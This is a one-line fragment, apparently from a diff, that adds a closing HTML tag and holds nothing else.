+</html>
